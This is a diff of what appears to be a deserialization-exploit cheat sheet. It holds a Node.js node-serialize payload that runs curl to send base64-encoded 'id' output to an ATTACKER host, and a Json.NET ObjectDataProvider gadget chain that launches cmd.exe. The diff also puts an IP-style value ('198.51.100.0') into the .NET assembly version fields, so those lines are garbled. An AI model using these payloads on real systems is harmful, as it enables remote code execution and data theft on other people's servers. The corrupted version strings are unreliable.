@@ -538,7 +538,7 @@ var payload = '{"rce":"_$$ND_FUNC$$_function(){require(\'child_process\').exec(\
 // When unserialize() processes this, it executes the function
 
 // Full HTTP exploit (in cookie or body):
-{"username":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://ATTACKER/?x=$(id|base64)',function(e,o,s){});}()","email":"<EMAIL-REDACTED>"}
+{"username":"_$$ND_FUNC$$_function(){require('child_process').exec('curl http://ATTACKER/?x=$(id|base64)',function(e,o,s){});}()","email":"test@test.com"}
 ```
 
 ### funcster
@@ -1041,14 +1041,14 @@ Blacklist3r.exe --viewstate "BASE64_VIEWSTATE" --path "/page.aspx" --apppath "/"
 
 // Payload — ObjectDataProvider chain:
 {
-  "$type": "System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
+  "$type": "System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=198.51.100.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
   "MethodName": "Start",
   "MethodParameters": {
     "$type": "System.Collections.ArrayList, mscorlib",
     "$values": ["cmd.exe", "/c calc"]
   },
   "ObjectInstance": {
-    "$type": "System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"
+    "$type": "System.Diagnostics.Process, System, Version=198.51.100.0, Culture=neutral, PublicKeyToken=b77a5c561934e089"
   }
 }
 
